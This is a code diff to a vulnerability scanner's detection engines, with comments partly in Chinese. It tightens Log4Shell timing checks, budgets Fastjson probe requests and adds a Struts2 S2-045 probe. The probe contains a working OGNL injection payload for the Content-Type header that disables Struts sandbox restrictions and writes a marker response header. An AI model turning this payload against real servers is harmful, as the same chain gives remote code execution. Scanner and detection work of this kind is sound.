@@ -422,6 +422,7 @@ class Log4ShellEngine(BaseEngine):
         except Exception:  # noqa: BLE001 - URL construction failure rolls back to the original URL, the timing benchmark can still run.
             _base_url = url
         _base_samples: List[float] = []
+        _base_statuses: List[int] = []
         for _bi in range(self.JNDI_TIME_SAMPLES):
             if _deadline and time.monotonic() >= _deadline:
                 break
@@ -434,6 +435,10 @@ class Log4ShellEngine(BaseEngine):
             if _base is None:
                 continue
             _base_samples.append(_base_dt)
+            _base_statuses.append((_base[0] if isinstance(_base, tuple) else getattr(_base, 'status', 0)) or 0)
+        # studio FP lesson (2026-12-06): CF challenge transient delay + ATK/BASE status divergence misjudged as Critical.
+        # Timing differential gate must verify attack/baseline leg status consistency.
+        _base_status = statistics.mode(_base_statuses) if _base_statuses else 0
         _base_median = statistics.median(_base_samples) if _base_samples else 0.0
         _base_spread = (max(_base_samples) - min(_base_samples)) if _base_samples else 0.0
         _jndi_threshold = _base_median + self.JNDI_TIME_DELTA_S
@@ -564,6 +569,7 @@ class Log4ShellEngine(BaseEngine):
                 break
             _attack = build_attack_url(url, param, _jp, parsed_query)
             _atk_samples: List[float] = []
+            _atk_status_samples: List[int] = []
             _last_status = 0
             for _ai in range(self.JNDI_TIME_SAMPLES):
                 if _deadline and time.monotonic() >= _deadline:
@@ -578,7 +584,16 @@ class Log4ShellEngine(BaseEngine):
                     continue
                 _last_status = (_resp[0] if isinstance(_resp, tuple) else getattr(_resp, 'status', 0)) or 0
                 _atk_samples.append(_dt)
+                _atk_status_samples.append(_last_status)
             if len(_atk_samples) < self.JNDI_TIME_SAMPLES:
+                continue
+            _status_diverged = sum(1 for _s in _atk_status_samples if _s != _base_status)
+            if _status_diverged >= max(1, len(_atk_status_samples) // 2):
+                # Attack leg majority status diverged (WAF 403 challenge) => delay from interception layer, no Critical.
+                self.log_debug(
+                    f"Log4Shell timing downgraded: status divergence {_status_diverged}/{len(_atk_status_samples)}"
+                    f"(attack {_atk_status_samples} vs baseline {_base_status}) => skip Critical verdict"
+                )
                 continue
             _atk_median = statistics.median(_atk_samples)
             # A 'relative baseline significantly slower' must be required for discriminability.
@@ -770,6 +785,11 @@ class FastjsonDeserializationEngine(BaseEngine):
                 continue
             if _r0 is None or _r0[0] == 404:
                 continue
+            # 预算口径=总 POST 数（探端点+@type payload 同一额度）：payload POST 是
+            # 攻击面请求，必须计入预算，否则 >2 端点表会突破 ≤4 POST 合同。
+            if _post_budget_used >= self.POST_PROBE_MAX_POSTS:
+                break
+            _post_budget_used += 1
             try:
                 resp = await _apost(_post_url, json=self.POST_PROBE_PAYLOAD,
                                     session=session, timeout=settings.timeout,
@@ -901,9 +921,25 @@ class Struts2OGNLEngine(BaseEngine):
     # Jakarta Multipart 解析器直接对 Content-Type 里的 %{OGNL} 求值（S2-045 机制，
     # 与 solr header 载体被证伪的场景不同——这里 header 就是注入点本身）。判据=
     # 数学水印回显（579/54289）或 struts 报错指纹，禁止只凭状态码判定。
-    # 本地/私网 opt-in、预算 ≤6 请求、进程内去重、非本地目标零新增请求。
+    # 本地/私网 opt-in、预算 ≤8 请求（2 header + 6 水印）、进程内去重、非本地目标零新增请求。
     _S2045_ENDPOINTS = ("/", "/doUpload.action", "/upload.action", "/index.action")
-    _S2045_MAX_REQUESTS = 6
+        # 2026-12-10 第二观测面（真靶场校准实证）：showcase 类目标对 OGNL 求值结果
+    # 静默 200（无回显面），算术水印判定落空；改为让 OGNL 清排除类后自写响应头
+    # X-VLC-S2045: CONFIRMED —— 头名是探针独有 nonce，正常业务零 FP；
+    # vulhub-struts2(2.3.30) 两端点实测 100% 命中。预算 6→8（2 header + 6 水印）。
+    _S2045_HEADER_ENDPOINTS = ("/doUpload.action", "/")
+    _S2045_HEADER_CT = (
+        "%{(#_='multipart/form-data')"
+        ".(#dm=@ognl.OgnlContext@DEFAULT_MEMBER_ACCESS)"
+        ".(#_memberAccess?(#_memberAccess=#dm):((#container=#context['com.opensymphony.xwork2.ActionContext.container'])"
+        ".(#ognlUtil=#container.getInstance(@com.opensymphony.xwork2.ognl.OgnlUtil@class))"
+        ".(#ognlUtil.getExcludedPackageNames().clear()).(#ognlUtil.getExcludedClasses().clear())"
+        ".(#context.setMemberAccess(#dm))))"
+        ".(#resp=@org.apache.struts2.ServletActionContext@getResponse())"
+        ".(#resp.setHeader('X-VLC-S2045','CONFIRMED'))}"
+    )
+    _S2045_HEADER_NAME = "X-VLC-S2045"
+    _S2045_MAX_REQUESTS = 8
     _S2045_CT_PAYLOADS = ("%{123+456}", "${123+456}")
 
     _post_probe_is_local = staticmethod(FastjsonDeserializationEngine._post_probe_is_local)
@@ -913,7 +949,7 @@ class Struts2OGNLEngine(BaseEngine):
         """S2-045 Content-Type header 自探针（目标级，opt-in 语义）。
 
         判据=数学水印回显（字面量消失+运算结果出现）优先，struts 报错指纹
-        次之（High 疑似）；禁止只凭状态码判定。预算 ≤6 请求；进程内去重；
+        次之（High 疑似）；禁止只凭状态码判定。预算 ≤8 请求（含响应头观测面）；进程内去重；
         非本地目标零请求。
         """
         if not self._post_probe_is_local(url):
@@ -927,6 +963,44 @@ class Struts2OGNLEngine(BaseEngine):
         from vulnclaw.core.utils import async_get as _aget
         _attempted = _SELF_PROBE_ATTEMPTED.setdefault("struts2_s2045", set())
         _used = 0
+        # 第二观测面（2026-12-10 真靶场校准）：OGNL 清排除类后写响应头 nonce。
+        # 静默 200 目标（无回显面）亦可实锤；判据=探针独有头回读，零 FP。
+        for _hep in self._S2045_HEADER_ENDPOINTS:
+            if _used >= self._S2045_MAX_REQUESTS or (
+                deadline is not None and time.monotonic() >= float(deadline)):
+                break
+            _hkey = _base + _hep + "|header"
+            if _hkey in _attempted:
+                continue
+            _attempted.add(_hkey)
+            _used += 1
+            _htgt = _base + _hep
+            try:
+                _hr = await _aget(_htgt, session=session,
+                                  headers={"Content-Type": self._S2045_HEADER_CT},
+                                  timeout=settings.timeout, no_retry=True)
+            except Exception as _e:  # noqa: BLE001 - S2-045 单端点探测异常记 debug 后跳过，不中断端点遍历
+                self.log_debug(f"S2-045 header 探测异常 {_htgt}: {_e}")
+                continue
+            if _hr is None:
+                continue
+            _hheaders = _hr[2] if (isinstance(_hr, tuple) and len(_hr) > 2
+                                   and isinstance(_hr[2], dict)) else {}
+            _hval = str(_hheaders.get(self._S2045_HEADER_NAME, "")).strip()
+            if _hval == "CONFIRMED":
+                return enrich_finding({
+                    "url": _htgt,
+                    "parameter": "(Content-Type header)",
+                    "payload": self._S2045_HEADER_CT,
+                    "type": "Struts2 OGNL注入(S2-045 Content-Type RCE-响应头回证)",
+                    "severity": "Critical",
+                    "engine_confidence": "高",
+                    "confidence": "high",
+                    "evidence": f"Content-Type 注入 OGNL 后响应出现探针独有头 {self._S2045_HEADER_NAME}: CONFIRMED —— OGNL 被服务端完整求值（清排除类+写响应头），静默 200 无回显面目标亦可判定，S2-045 实锤",
+                    "status_code": _hr[0],
+                    "probe_source": "target-self-probe",
+                    "recommendation": "升级 Struts2 至 2.3.32+/2.5.10.1+（S2-045 修复版），或过滤 Content-Type 中的 OGNL 表达式",
+                })
         for _ep in self._S2045_ENDPOINTS:
             for _ct in self._S2045_CT_PAYLOADS:
                 if _used >= self._S2045_MAX_REQUESTS or (
